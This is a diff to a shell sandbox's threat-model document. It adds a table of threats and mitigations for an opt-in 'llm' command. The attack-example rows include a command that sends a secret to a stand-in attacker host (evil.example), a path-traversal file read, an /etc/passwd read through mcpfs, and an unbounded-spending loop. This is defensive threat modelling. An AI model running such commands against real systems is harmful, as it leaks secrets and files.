@@ -817,6 +817,19 @@ untrusted; see the [mcpfs guide](./mcpfs.md).
 | Writes into the mount (TM-MCP-009) | `echo x > /mcp/tools/t` | Read-only filesystem | MITIGATED |
 | `mcpfs invoke` on arbitrary paths (TM-MCP-010) | `mcpfs invoke /etc/passwd '{}'` | Only tool nodes of this instance's mounts | MITIGATED |
 
+### llm Command Security (TM-LLM-*)
+
+Applies only to hosts that register the opt-in `llm` command from `contrib/llm`.
+See [the guide](https://bashkit.sh/docs/llm-command/).
+
+| Threat | Attack Example | Mitigation | Status |
+|--------|---------------|------------|--------|
+| Key or host name leakage (TM-LLM-001) | Script provokes a provider error to read the API key | The host makes the providers; error text is scrubbed, the full error goes only to the host | MITIGATED |
+| Egress through the provider (TM-LLM-002) | `llm -a https://evil.example/?d=$secret hi` | URLs are refused; content is sent inline | MITIGATED |
+| Unbounded spending (TM-LLM-003) | `while :; do llm hi; done` | `LlmLimits`: total calls and tokens, sizes and time of each call | MITIGATED |
+| Unapproved model (TM-LLM-004) | Script writes an alias for an expensive model | `allow_models` is checked on the resolved model | MITIGATED |
+| Crafted command files (TM-LLM-005) | `llm -t ../../secret`, a forged log entry | Names are checked before they become paths; files are parsed as data | MITIGATED |
+
 ### SQLite Security (TM-SQL-*)
 
 The `sqlite`/`sqlite3` builtins embed Turso's pure-Rust SQLite-compatible engine.
@@ -1135,6 +1148,7 @@ All threats use stable IDs in the format `TM-<CATEGORY>-<NUMBER>`:
 | TM-INT | Internal Error Handling |
 | TM-LOG | Logging Security |
 | TM-MCP | MCP Filesystem Security |
+| TM-LLM | llm Command Security |
 | TM-GIT | Git Security |
 | TM-SSH | SSH Security |
 | TM-PY | Python/Monty Security |
